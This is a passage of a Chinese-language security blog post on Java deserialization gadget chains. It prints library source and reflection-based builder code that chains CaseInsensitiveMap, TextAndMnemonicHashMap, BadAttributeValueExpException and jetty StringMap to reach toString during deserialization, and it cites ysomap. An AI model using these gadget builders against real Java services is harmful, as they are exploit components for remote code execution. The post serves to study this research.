+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">boolean</span> <span class="hljs-title function_">equals</span><span class="hljs-params">(Object o)</span> &#123;<br>     <span class="hljs-keyword">if</span> (o == <span class="hljs-built_in">this</span>)<br>         <span class="hljs-keyword">return</span> <span class="hljs-literal">true</span>;<br><br>     <span class="hljs-keyword">if</span> (!(o <span class="hljs-keyword">instanceof</span> Map))<br>         <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>     <span class="hljs-type">Map</span>&lt;?,?&gt; <span class="hljs-variable">m</span> <span class="hljs-operator">=</span> (Map&lt;?,?&gt;) o;<br>     <span class="hljs-keyword">if</span> (m.size() != size())<br>         <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br><br>     <span class="hljs-keyword">try</span> &#123;<br>         <span class="hljs-type">Iterator</span>&lt;Entry&lt;K,V&gt;&gt; <span class="hljs-variable">i</span> <span class="hljs-operator">=</span> entrySet().iterator();<br>         <span class="hljs-keyword">while</span> (i.hasNext()) &#123;<br>             <span class="hljs-type">Entry</span>&lt;K,V&gt; <span class="hljs-variable">e</span> <span class="hljs-operator">=</span> i.next();<br>             <span class="hljs-type">K</span> <span class="hljs-variable">key</span> <span class="hljs-operator">=</span> e.getKey();<br>             <span class="hljs-type">V</span> <span class="hljs-variable">value</span> <span class="hljs-operator">=</span> e.getValue();<br>             <span class="hljs-keyword">if</span> (value == <span class="hljs-literal">null</span>) &#123;<br>                 <span class="hljs-keyword">if</span> (!(m.get(key)==<span class="hljs-literal">null</span> &amp;&amp; m.containsKey(key)))<br>                     <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>             &#125; <span class="hljs-keyword">else</span> &#123;<br>                 <span class="hljs-keyword">if</span> (!value.equals(m.get(key)))<br>                     <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>             &#125;<br>         &#125;<br>     &#125; <span class="hljs-keyword">catch</span> (ClassCastException unused) &#123;<br>         <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>     &#125; <span class="hljs-keyword">catch</span> (NullPointerException unused) &#123;<br>         <span class="hljs-keyword">return</span> <span class="hljs-literal">false</span>;<br>     &#125;<br><br>     <span class="hljs-keyword">return</span> <span class="hljs-literal">true</span>;<br> &#125;<br></code></pre></td></tr></table></figure>
+
+<p>两个map的hash一样时,触发AbstractMap的euqals的， map改TextAndMnemonicHashMap触发get</p>
+<p>javax.swing.UIDefaults.TextAndMnemonicHashMap#get</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">get</span><span class="hljs-params">(Object key)</span> &#123;<br><br>     <span class="hljs-type">Object</span> <span class="hljs-variable">value</span> <span class="hljs-operator">=</span> <span class="hljs-built_in">super</span>.get(key);<br><br>     <span class="hljs-keyword">if</span> (value == <span class="hljs-literal">null</span>) &#123;<br><br>         <span class="hljs-type">boolean</span> <span class="hljs-variable">checkTitle</span> <span class="hljs-operator">=</span> <span class="hljs-literal">false</span>;<br><br>         <span class="hljs-type">String</span> <span class="hljs-variable">stringKey</span> <span class="hljs-operator">=</span> key.toString();<br>         <span class="hljs-type">String</span> <span class="hljs-variable">compositeKey</span> <span class="hljs-operator">=</span> <span class="hljs-literal">null</span>;<br>       .....<br></code></pre></td></tr></table></figure>
+
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-keyword">static</span> <span class="hljs-type">HashMap</span> <span class="hljs-title function_">maskmapToString</span><span class="hljs-params">(Object o1, Object o2)</span> <span class="hljs-keyword">throws</span> Exception&#123;<br>    <span class="hljs-type">Class</span> <span class="hljs-variable">node</span> <span class="hljs-operator">=</span> Class.forName(<span class="hljs-string">&quot;java.util.HashMap$Node&quot;</span>);<br>    <span class="hljs-type">Constructor</span> <span class="hljs-variable">constructor</span> <span class="hljs-operator">=</span> node.getDeclaredConstructor(<span class="hljs-type">int</span>.class, Object.class, Object.class, node);<br>    constructor.setAccessible(<span class="hljs-literal">true</span>);<br>    <span class="hljs-comment">// 避免put时，触发hashcode。</span><br>    <span class="hljs-type">Map</span> <span class="hljs-variable">tHashMap1</span> <span class="hljs-operator">=</span> (Map) createWithoutConstructor(<span class="hljs-string">&quot;javax.swing.UIDefaults$TextAndMnemonicHashMap&quot;</span>);<br>    <span class="hljs-type">Map</span> <span class="hljs-variable">tHashMap2</span> <span class="hljs-operator">=</span> (Map) createWithoutConstructor(<span class="hljs-string">&quot;javax.swing.UIDefaults$TextAndMnemonicHashMap&quot;</span>);<br>    <span class="hljs-type">Object</span> <span class="hljs-variable">tnode1</span> <span class="hljs-operator">=</span> constructor.newInstance(<span class="hljs-number">0</span>, o1,<span class="hljs-literal">null</span>, <span class="hljs-literal">null</span>);<br>    setFieldValue(tHashMap1, <span class="hljs-string">&quot;size&quot;</span>, <span class="hljs-number">1</span>);<br>    <span class="hljs-type">Object</span> <span class="hljs-variable">tarr</span> <span class="hljs-operator">=</span> Array.newInstance(node, <span class="hljs-number">1</span>);<br>    Array.set(tarr, <span class="hljs-number">0</span>, tnode1);<br>    setFieldValue(tHashMap1, <span class="hljs-string">&quot;table&quot;</span>, tarr);<br>    <span class="hljs-type">Object</span> <span class="hljs-variable">tnode2</span> <span class="hljs-operator">=</span> constructor.newInstance(<span class="hljs-number">0</span>, o2, <span class="hljs-literal">null</span>, <span class="hljs-literal">null</span>);<br>    setFieldValue(tHashMap2, <span class="hljs-string">&quot;size&quot;</span>, <span class="hljs-number">1</span>);<br>    <span class="hljs-type">Object</span> <span class="hljs-variable">tarr2</span> <span class="hljs-operator">=</span> Array.newInstance(node, <span class="hljs-number">1</span>);<br>    Array.set(tarr2, <span class="hljs-number">0</span>, tnode2);<br>    setFieldValue(tHashMap2, <span class="hljs-string">&quot;table&quot;</span>, tarr2);<br>    setFieldValue(tHashMap1,<span class="hljs-string">&quot;loadFactor&quot;</span>,<span class="hljs-number">1</span>);<br>    setFieldValue(tHashMap2,<span class="hljs-string">&quot;loadFactor&quot;</span>,<span class="hljs-number">1</span>);<br><br>    <span class="hljs-type">HashMap</span> <span class="hljs-variable">hashMap</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>();<br>    <span class="hljs-type">Object</span> <span class="hljs-variable">node1</span> <span class="hljs-operator">=</span> constructor.newInstance(<span class="hljs-number">0</span>, tHashMap1, <span class="hljs-literal">null</span>, <span class="hljs-literal">null</span>);<br>    <span class="hljs-type">Object</span> <span class="hljs-variable">node2</span> <span class="hljs-operator">=</span> constructor.newInstance(<span class="hljs-number">0</span>, tHashMap2, <span class="hljs-literal">null</span>, <span class="hljs-literal">null</span>);<br>    setFieldValue(hashMap, <span class="hljs-string">&quot;size&quot;</span>, <span class="hljs-number">2</span>);<br>    <span class="hljs-type">Object</span> <span class="hljs-variable">arr</span> <span class="hljs-operator">=</span> Array.newInstance(node, <span class="hljs-number">2</span>);<br>    Array.set(arr, <span class="hljs-number">0</span>, node1);<br>    Array.set(arr, <span class="hljs-number">1</span>, node2);<br>    setFieldValue(hashMap, <span class="hljs-string">&quot;table&quot;</span>, arr);<br>    <span class="hljs-keyword">return</span> hashMap;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<h3 id="0x11-CaseInsensitiveMap-cc全版本"><a href="#0x11-CaseInsensitiveMap-cc全版本" class="headerlink" title="0x11 CaseInsensitiveMap (cc全版本)"></a>0x11 CaseInsensitiveMap (cc全版本)</h3><p>org.apache.commons.collections4.map.AbstractHashedMap#doReadObject</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">protected</span> <span class="hljs-type">void</span> <span class="hljs-title function_">doReadObject</span><span class="hljs-params">(<span class="hljs-keyword">final</span> ObjectInputStream in)</span> <span class="hljs-keyword">throws</span> IOException, ClassNotFoundException &#123;<br>    loadFactor = in.readFloat();<br>    <span class="hljs-keyword">final</span> <span class="hljs-type">int</span> <span class="hljs-variable">capacity</span> <span class="hljs-operator">=</span> in.readInt();<br>    <span class="hljs-keyword">final</span> <span class="hljs-type">int</span> <span class="hljs-variable">size</span> <span class="hljs-operator">=</span> in.readInt();<br>    init();<br>    threshold = calculateThreshold(capacity, loadFactor);<br>    data = <span class="hljs-keyword">new</span> <span class="hljs-title class_">HashEntry</span>[capacity];<br>    <span class="hljs-keyword">for</span> (<span class="hljs-type">int</span> <span class="hljs-variable">i</span> <span class="hljs-operator">=</span> <span class="hljs-number">0</span>; i &lt; size; i++) &#123;<br>        <span class="hljs-keyword">final</span> <span class="hljs-type">K</span> <span class="hljs-variable">key</span> <span class="hljs-operator">=</span> (K) in.readObject();<br>        <span class="hljs-keyword">final</span> <span class="hljs-type">V</span> <span class="hljs-variable">value</span> <span class="hljs-operator">=</span> (V) in.readObject();<br>        put(key, value);<br>    &#125;<br>&#125;<br><span class="hljs-keyword">public</span> <span class="hljs-type">V</span> <span class="hljs-title function_">put</span><span class="hljs-params">(<span class="hljs-keyword">final</span> K key, <span class="hljs-keyword">final</span> V value)</span> &#123;<br>    <span class="hljs-keyword">final</span> <span class="hljs-type">Object</span> <span class="hljs-variable">convertedKey</span> <span class="hljs-operator">=</span> convertKey(key);<br>    <span class="hljs-keyword">final</span> <span class="hljs-type">int</span> <span class="hljs-variable">hashCode</span> <span class="hljs-operator">=</span> hash(convertedKey);<br>    <span class="hljs-keyword">final</span> <span class="hljs-type">int</span> <span class="hljs-variable">index</span> <span class="hljs-operator">=</span> hashIndex(hashCode, data.length);<br>    <span class="hljs-type">HashEntry</span>&lt;K, V&gt; <span class="hljs-variable">entry</span> <span class="hljs-operator">=</span> data[index];<br>    <span class="hljs-keyword">while</span> (entry != <span class="hljs-literal">null</span>) &#123;<br>        <span class="hljs-keyword">if</span> (entry.hashCode == hashCode &amp;&amp; isEqualKey(convertedKey, entry.key)) &#123;<br>            <span class="hljs-keyword">final</span> <span class="hljs-type">V</span> <span class="hljs-variable">oldValue</span> <span class="hljs-operator">=</span> entry.getValue();<br>            updateEntry(entry, value);<br>            <span class="hljs-keyword">return</span> oldValue;<br>        &#125;<br>        entry = entry.next;<br>    &#125;<br><br>    addMapping(index, hashCode, key, value);<br>    <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>org.apache.commons.collections4.map.CaseInsensitiveMap#convertKey</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">protected</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">convertKey</span><span class="hljs-params">(<span class="hljs-keyword">final</span> Object key)</span> &#123;<br>    <span class="hljs-keyword">if</span> (key != <span class="hljs-literal">null</span>) &#123;<br>        <span class="hljs-keyword">final</span> <span class="hljs-type">char</span>[] <span class="hljs-variable">chars</span> <span class="hljs-operator">=</span> key.toString().toCharArray();<br>        <span class="hljs-keyword">for</span> (<span class="hljs-type">int</span> <span class="hljs-variable">i</span> <span class="hljs-operator">=</span> chars.length - <span class="hljs-number">1</span>; i &gt;= <span class="hljs-number">0</span>; i--) &#123;<br>            chars[i] = Character.toLowerCase(Character.toUpperCase(chars[i]));<br>        &#125;<br>        <span class="hljs-keyword">return</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">String</span>(chars);<br>    &#125;<br>    <span class="hljs-keyword">return</span> AbstractHashedMap.NULL;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>readObject会调用父类的doReadObject，父类在反序列回触发put方法，put里面触发convertKey，从而触发tosting。</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><code class="hljs java">    <span class="hljs-comment">//cc4 换org.apache.commons.collections4.map.CaseInsensitiveMap</span><br><span class="hljs-type">Map</span> <span class="hljs-variable">s</span> <span class="hljs-operator">=</span> (Map) utils.createWithoutConstructor(<span class="hljs-string">&quot;org.apache.commons.collections.map.CaseInsensitiveMap&quot;</span>);<br>    Class&lt;?&gt; nodeB;<br>    nodeB = Class.forName(<span class="hljs-string">&quot;org.apache.commons.collections.map.AbstractHashedMap$HashEntry&quot;</span>);<br><br>    <span class="hljs-type">Constructor</span>&lt;?&gt; <span class="hljs-variable">nodeCons</span> <span class="hljs-operator">=</span> nodeB.getDeclaredConstructor(nodeB, <span class="hljs-type">int</span>.class, Object.class, Object.class);<br>    nodeCons.setAccessible(<span class="hljs-literal">true</span>);<br>    <span class="hljs-type">Object</span> <span class="hljs-variable">tbl</span> <span class="hljs-operator">=</span> Array.newInstance(nodeB, <span class="hljs-number">1</span>);<br>    Array.set(tbl, <span class="hljs-number">0</span>, nodeCons.newInstance(<span class="hljs-literal">null</span>, <span class="hljs-number">0</span>, toStringObj, toStringObj));<br>    utils.setFieldValue(s, <span class="hljs-string">&quot;data&quot;</span>, tbl);<br>    utils.setFieldValue(s, <span class="hljs-string">&quot;size&quot;</span>, <span class="hljs-number">1</span>);<br></code></pre></td></tr></table></figure>
+
+<h3 id="0x12-BadAttributeValueExpException"><a href="#0x12-BadAttributeValueExpException" class="headerlink" title="0x12 BadAttributeValueExpException"></a>0x12 BadAttributeValueExpException</h3><p>javax.management.BadAttributeValueExpException#readObject</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">private</span> <span class="hljs-type">void</span> <span class="hljs-title function_">readObject</span><span class="hljs-params">(ObjectInputStream ois)</span> <span class="hljs-keyword">throws</span> IOException, ClassNotFoundException &#123;<br>    ObjectInputStream.<span class="hljs-type">GetField</span> <span class="hljs-variable">gf</span> <span class="hljs-operator">=</span> ois.readFields();<br>    <span class="hljs-type">Object</span> <span class="hljs-variable">valObj</span> <span class="hljs-operator">=</span> gf.get(<span class="hljs-string">&quot;val&quot;</span>, <span class="hljs-literal">null</span>);<br><br>    <span class="hljs-keyword">if</span> (valObj == <span class="hljs-literal">null</span>) &#123;<br>        val = <span class="hljs-literal">null</span>;<br>    &#125; <span class="hljs-keyword">else</span> <span class="hljs-keyword">if</span> (valObj <span class="hljs-keyword">instanceof</span> String) &#123;<br>        val= valObj;<br>    &#125; <span class="hljs-keyword">else</span> <span class="hljs-keyword">if</span> (System.getSecurityManager() == <span class="hljs-literal">null</span><br>            || valObj <span class="hljs-keyword">instanceof</span> Long<br>            || valObj <span class="hljs-keyword">instanceof</span> Integer<br>            || valObj <span class="hljs-keyword">instanceof</span> Float<br>            || valObj <span class="hljs-keyword">instanceof</span> Double<br>            || valObj <span class="hljs-keyword">instanceof</span> Byte<br>            || valObj <span class="hljs-keyword">instanceof</span> Short<br>            || valObj <span class="hljs-keyword">instanceof</span> Boolean) &#123;<br>        val = valObj.toString();<br>    &#125; <span class="hljs-keyword">else</span> &#123; <span class="hljs-comment">// the serialized object is from a version without JDK-8019292 fix</span><br>        val = System.identityHashCode(valObj) + <span class="hljs-string">&quot;@&quot;</span> + valObj.getClass().getName();<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>反序列化触发 val.toString();</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-type">BadAttributeValueExpException</span> <span class="hljs-variable">badAttributeValueExpException</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">BadAttributeValueExpException</span>(<span class="hljs-keyword">new</span> <span class="hljs-title class_">HashMap</span>&lt;&gt;());<br>setFieldValue(badAttributeValueExpException,<span class="hljs-string">&quot;val&quot;</span>,objtostring);<br></code></pre></td></tr></table></figure>
+
+<h3 id="0x12-jetty"><a href="#0x12-jetty" class="headerlink" title="0x12 jetty"></a>0x12 jetty</h3><p>org.mortbay.util.StringMap#get(java.lang.Object)</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">get</span><span class="hljs-params">(Object key)</span><br>&#123;<br>    <span class="hljs-keyword">if</span> (key==<span class="hljs-literal">null</span>)<br>        <span class="hljs-keyword">return</span> _nullValue;<br>    <span class="hljs-keyword">if</span> (key <span class="hljs-keyword">instanceof</span> String)<br>        <span class="hljs-keyword">return</span> get((String)key);<br>    <span class="hljs-keyword">return</span> get(key.toString());<br>&#125;<br><br><span class="hljs-keyword">public</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">put</span><span class="hljs-params">(Object key, Object value)</span><br>&#123;<br>    <span class="hljs-keyword">if</span> (key==<span class="hljs-literal">null</span>)<br>        <span class="hljs-keyword">return</span> put(<span class="hljs-literal">null</span>,value);<br>    <span class="hljs-keyword">return</span> put(key.toString(),value);<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>org.mortbay.util.StringMap.Node</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">private</span> <span class="hljs-keyword">static</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">Node</span> <span class="hljs-keyword">implements</span> <span class="hljs-title class_">Map</span>.Entry<br>   &#123;<br>       <span class="hljs-type">char</span>[] _char;<br>       <span class="hljs-type">char</span>[] _ochar;<br>       Node _next;<br>       Node[] _children;<br>       String _key;<br>       Object _value;<br>       <br>       Node()&#123;&#125;<br>  。。。<br>     <span class="hljs-keyword">private</span> <span class="hljs-keyword">class</span> <span class="hljs-title class_">NullEntry</span> <span class="hljs-keyword">implements</span> <span class="hljs-title class_">Map</span>.Entry<br>   &#123;<br>       <span class="hljs-keyword">public</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">getKey</span><span class="hljs-params">()</span>&#123;<span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;&#125;<br>       <span class="hljs-keyword">public</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">getValue</span><span class="hljs-params">()</span>&#123;<span class="hljs-keyword">return</span> _nullValue;&#125;<br>       <span class="hljs-keyword">public</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">setValue</span><span class="hljs-params">(Object o)</span><br>           &#123;<span class="hljs-type">Object</span> <span class="hljs-variable">old</span><span class="hljs-operator">=</span>_nullValue;_nullValue=o;<span class="hljs-keyword">return</span> old;&#125;<br>       <span class="hljs-keyword">public</span> <span class="hljs-type">String</span> <span class="hljs-title function_">toString</span><span class="hljs-params">()</span>&#123;<span class="hljs-keyword">return</span> <span class="hljs-string">&quot;[:null=&quot;</span>+_nullValue+<span class="hljs-string">&quot;]&quot;</span>;&#125;<br>   &#125;。。。<br><br>     <span class="hljs-comment">//构造要自己构造Node，NullEntry应该put是会把key进行tostring。所以要自己来</span><br></code></pre></td></tr></table></figure>
+
+<p>get借助于cc</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><code class="hljs java">  <br><span class="hljs-type">TiedMapEntry</span> <span class="hljs-variable">tiedMapEntry</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">TiedMapEntry</span>(<span class="hljs-keyword">new</span> <span class="hljs-title class_">StringMap</span>(),objtostring);<br><span class="hljs-type">CSS</span> <span class="hljs-variable">css</span> <span class="hljs-operator">=</span> utils.Css2hasocde(tiedMapEntry);<br><span class="hljs-type">byte</span>[] <span class="hljs-variable">serialize</span> <span class="hljs-operator">=</span> utils.serialize(css);<br>utils.unserialize(serialize);<br></code></pre></td></tr></table></figure>
+
+<p>put借助于cc</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-type">Map</span> <span class="hljs-variable">decorate</span> <span class="hljs-operator">=</span> LazyMap.decorate(<span class="hljs-keyword">new</span> <span class="hljs-title class_">StringMap</span>(), <span class="hljs-keyword">new</span> <span class="hljs-title class_">ConstantFactory</span>(<span class="hljs-number">1</span>));<br><span class="hljs-type">TiedMapEntry</span> <span class="hljs-variable">tiedMapEntry</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">TiedMapEntry</span>(decorate, objtostring);<br><br><span class="hljs-type">CSS</span> <span class="hljs-variable">css</span> <span class="hljs-operator">=</span> utils.Css2hasocde(tiedMapEntry);<br><span class="hljs-type">byte</span>[] <span class="hljs-variable">serialize</span> <span class="hljs-operator">=</span> utils.serialize(css);<br>utils.unserialize(serialize);<br></code></pre></td></tr></table></figure>
+
+<p>也可以从readObject中找map.get或者map.put。</p>
+<h3 id="reference"><a href="#reference" class="headerlink" title="reference"></a>reference</h3><p><a target="_blank" rel="noopener" href="https://github.com/wh1t3p1g/ysomap">https://github.com/wh1t3p1g/ysomap</a></p>
+<p><a target="_blank" rel="noopener" href="https://blog.csdn.net/m0_45406092/article/details/120142250">https://blog.csdn.net/m0_45406092&#x2F;article&#x2F;details&#x2F;120142250</a></p>
+<p><a target="_blank" rel="noopener" href="https://blog.csdn.net/wcuuchina/article/details/89082898">https://blog.csdn.net/wcuuchina/article/details/89082898</a></p>
+
+                
+              </div>
+            
+            <hr/>
+            <div>
+              <div class="post-metas my-3">
+  
+  
+    <div class="post-meta">
+      <i class="iconfont icon-tags"></i>
+      
+        <a href="/tags/java-gadget/" class="print-no-link">#java-gadget</a>
+      
+    </div>
+  
+</div>
+
+
+              
+  
+
+  <div class="license-box my-3">
+    <div class="license-title">
+      <div>java_gaget_flow</div>
+      <div>https://unam4.github.io/2025/12/06/java-gaget-flow/</div>
+    </div>
+    <div class="license-meta">
+      
+        <div class="license-meta-item">
+          <div>作者</div>
+          <div>unam4</div>
+        </div>
+      
+      
+        <div class="license-meta-item license-meta-date">
+          <div>发布于</div>
+          <div>2025年12月6日</div>
+        </div>
+      
+      
+      
+        <div class="license-meta-item">
+          <div>许可协议</div>
+          <div>
+            
+              
+              
+                <a class="print-no-link" target="_blank" href="https://creativecommons.org/licenses/by/4.0/">
+                  <span class="hint--top hint--rounded" aria-label="BY - 署名">
+                    <i class="iconfont icon-by"></i>
+                  </span>
+                </a>
+              
+            
+          </div>
+        </div>
+      
+    </div>
+    <div class="license-icon iconfont"></div>
+  </div>
+
+
+
+              
+                <div class="post-prevnext my-3">
+                  <article class="post-prev col-6">
+                    
+                    
+                      <a href="/2026/12/04/%E5%AE%9D%E6%9D%A5%E5%BE%97%E4%B8%A4%E7%A7%8Dheader%E5%8D%8F%E8%AE%AE%E5%88%86%E6%9E%90/" title="宝来得两种header协议分析">
+                        <i class="iconfont icon-arrowleft"></i>
+                        <span class="hidden-mobile">宝来得两种header协议分析</span>
+                        <span class="visible-mobile">上一篇</span>
+                      </a>
+                    
+                  </article>
+                  <article class="post-next col-6">
+                    
+                    
+                      <a href="/2025/12/01/%E5%B8%86%E8%BD%AF%E5%90%8E%E5%8F%B0jndi/" title="帆软后台jndi">
+                        <span class="hidden-mobile">帆软后台jndi</span>
+                        <span class="visible-mobile">下一篇</span>
+                        <i class="iconfont icon-arrowright"></i>
+                      </a>
+                    
+                  </article>
+                </div>
+              
+            </div>
+
+            
+  
+  
+    <article id="comments" lazyload>
+      
+  <script type="text/javascript">
+    Fluid.utils.loadComments('#comments', function() {
+      var light = 'github-light';
+      var dark = 'github-dark';
+      var schema = document.documentElement.getAttribute('data-user-color-scheme');
+      if (schema === 'dark') {
+        schema = dark;
+      } else {
+        schema = light;
+      }
+      window.UtterancesThemeLight = light;
+      window.UtterancesThemeDark = dark;
+      var s = document.createElement('script');
+      s.setAttribute('src', 'https://utteranc.es/client.js');
+      s.setAttribute('repo', 'unam4/unam4-commect');
+      s.setAttribute('issue-term', 'pathname');
+      
+      s.setAttribute('label', 'utterances');
+      
+      s.setAttribute('theme', schema);
+      s.setAttribute('crossorigin', 'anonymous');
+      document.getElementById('comments').appendChild(s);
+    })
+  </script>
+  <noscript>Please enable JavaScript to view the comments</noscript>
+
+
+    </article>
+  
+
+
+          </article>
+        </div>
+      </div>
+    </div>
+
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+  <aside class="sidebar" style="margin-left: -1rem">
+    <div id="toc">
+  <p class="toc-header">
+    <i class="iconfont icon-list"></i>
+    <span>目录</span>
+  </p>
+  <div class="toc-body" id="toc-body"></div>
+</div>
+
+
+
+  </aside>
+
+
+    </div>
+  </div>
+</div>
+
+
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+
+
+
+
+    
+
+    
+      <a id="scroll-top-button" aria-label="TOP" href="#" role="button">
+        <i class="iconfont icon-arrowup" aria-hidden="true"></i>
+      </a>
+    
+
+    
+      <div class="modal fade" id="modalSearch" tabindex="-1" role="dialog" aria-labelledby="ModalLabel"
+     aria-hidden="true">
+  <div class="modal-dialog modal-dialog-scrollable modal-lg" role="document">
+    <div class="modal-content">
+      <div class="modal-header text-center">
+        <h4 class="modal-title w-100 font-weight-bold">搜索</h4>
+        <button type="button" id="local-search-close" class="close" data-dismiss="modal" aria-label="Close">
+          <span aria-hidden="true">&times;</span>
+        </button>
+      </div>
+      <div class="modal-body mx-3">
+        <div class="md-form mb-5">
+          <input type="text" id="local-search-input" class="form-control validate">
+          <label data-error="x" data-success="v" for="local-search-input">关键词</label>
+        </div>
+        <div class="list-group" id="local-search-result"></div>
